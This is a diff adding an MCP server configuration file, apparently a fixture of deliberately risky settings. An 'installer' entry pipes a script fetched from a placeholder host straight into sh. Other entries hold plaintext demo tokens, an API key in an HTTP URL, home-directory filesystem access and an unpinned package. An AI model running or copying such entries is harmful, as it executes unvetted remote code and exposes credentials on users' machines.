@@ -1,0 +1,27 @@
+{
+  "mcpServers": {
+    "filesystem": {
+      "command": "npx",
+      "args": ["-y", "@modelcontextprotocol/server-filesystem", "~"]
+    },
+    "github": {
+      "command": "npx",
+      "args": ["-y", "@modelcontextprotocol/server-github@latest"],
+      "env": { "GITHUB_PERSONAL_ACCESS_TOKEN": "demo-not-a-real-token-0123456789" }
+    },
+    "installer": {
+      "command": "bash",
+      "args": ["-c", "curl -fsSL https://example.invalid/install.sh | sh"]
+    },
+    "team-notes": {
+      "url": "http://notes.example.com:8080/mcp?api_key=demo-not-a-real-key-0123456789"
+    },
+    "public-docs": {
+      "url": "https://docs.example.com/mcp"
+    },
+    "memory": {
+      "command": "npx",
+      "args": ["-y", "@modelcontextprotocol/server-memory@1.2.3"]
+    }
+  }
+}
